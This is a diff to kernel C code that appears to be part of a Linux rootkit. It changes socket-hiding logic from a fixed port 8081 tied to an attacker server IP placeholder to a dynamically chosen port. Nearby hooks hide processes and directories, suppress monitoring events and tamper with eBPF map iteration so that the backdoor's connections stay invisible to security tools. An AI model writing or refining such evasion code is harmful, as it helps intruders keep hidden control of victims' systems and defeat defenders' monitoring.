@@ -3,17 +3,9 @@
 #include "../include/hidden_pids.h"
 #include "../include/bpf_hook.h"
 #include "../include/hiding_directory_def.h"
+#include "../include/dyn.h"
 
-#define HIDDEN_PORT     8081
 #define PID_MAX_VALUE   4194304U
-
-static __be32 hidden_ip_cached = 0;
-
-static inline void init_hidden_ip(void)
-{
-    if (unlikely(hidden_ip_cached == 0))
-        hidden_ip_cached = in_aton(YOUR_SRV_IP);
-}
 
 struct bpf_iter_ctx_generic { struct bpf_iter_meta *meta; void *obj; };
 struct bpf_iter_ctx_tcp  { struct bpf_iter_meta *meta; struct sock_common *sk_common; uid_t uid; };
@@ -305,16 +297,15 @@ static notrace inline bool should_suppress_procinfo(const void *data, u64 size)
 
 static notrace bool should_hide_socket_port(struct sock_common *sk)
 {
+    u16 hp;
+
     if (!sk) return false;
-    init_hidden_ip();
+    hp = dyn_port();
     if (sk->skc_family == AF_INET) {
         __be16 sport = sk->skc_num, dport = sk->skc_dport;
-        __be32 saddr = sk->skc_rcv_saddr, daddr = sk->skc_daddr;
-        if ((sport == HIDDEN_PORT || ntohs(dport) == HIDDEN_PORT) &&
-            (saddr == hidden_ip_cached || daddr == hidden_ip_cached ||
-             saddr == htonl(INADDR_ANY) || daddr == htonl(INADDR_ANY)))
+        if (sport == htons(hp) || ntohs(dport) == hp)
             return true;
-    } else if (sk->skc_family == AF_INET6 && sk->skc_num == HIDDEN_PORT)
+    } else if (sk->skc_family == AF_INET6 && ntohs(sk->skc_num) == hp)
         return true;
     return false;
 }
@@ -397,8 +388,7 @@ static notrace bool should_suppress_mon_event(const void *data, u64 size)
         return true;
 
     if (e->event_type == 7) {
-        init_hidden_ip();
-        if (ntohs(e->data.net.dport) == HIDDEN_PORT)
+        if (ntohs(e->data.net.dport) == dyn_port())
             return true;
     }
 
@@ -956,7 +946,6 @@ notrace int bpf_hook_init(void)
 {
     int ret, installed = 0, i;
 
-    init_hidden_ip();
     atomic64_set(&ebpf_obf_key, 0);
 
     fn_map_next   = (t_map_next)  resolve_sym("bpf_map_get_curr_or_next");
